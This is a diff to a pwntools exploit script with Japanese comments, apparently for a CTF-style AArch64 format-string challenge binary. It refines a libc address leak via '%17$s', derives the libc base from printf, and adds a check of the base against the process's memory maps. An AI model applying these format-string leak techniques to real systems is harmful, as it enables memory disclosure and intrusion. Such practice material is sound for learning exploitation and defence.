@@ -13,7 +13,7 @@ def main() -> bool:
     アドレスに含まれる NUL はそのまま置ける（0x09〜0x0d と 0x20 だけが禁じ手）。
     """
     elf = ELF("./hello_aarch64_fmt", checksec=False)
-    libc = ELF(LIBC_PATH, checksec=False)
+    libc = libc_elf()
     
     def read_at(io, addr):
         fmt = b"%17$s|"
@@ -43,6 +43,14 @@ def main() -> bool:
         printf_addr = int.from_bytes(raw[:8].ljust(8, b"\x00"), "little")
         base_libc = printf_addr - libc.symbols["printf"]
         if base_libc & 0xFFF:
+            io.close()
+            continue
+
+        # リークから出したベースを、プロセスの maps と突き合わせる（README の「検算」）。
+        # maps が読めない環境（qemu で見えない等）ではスキップし、読めたときだけ照合する。
+        mapped = libc_base(io.pid)
+        if mapped is not None and mapped != base_libc:
+            log.info(f"attempt {attempt}: maps の libc={mapped:#x} とリーク {base_libc:#x} が食い違う")
             io.close()
             continue
 
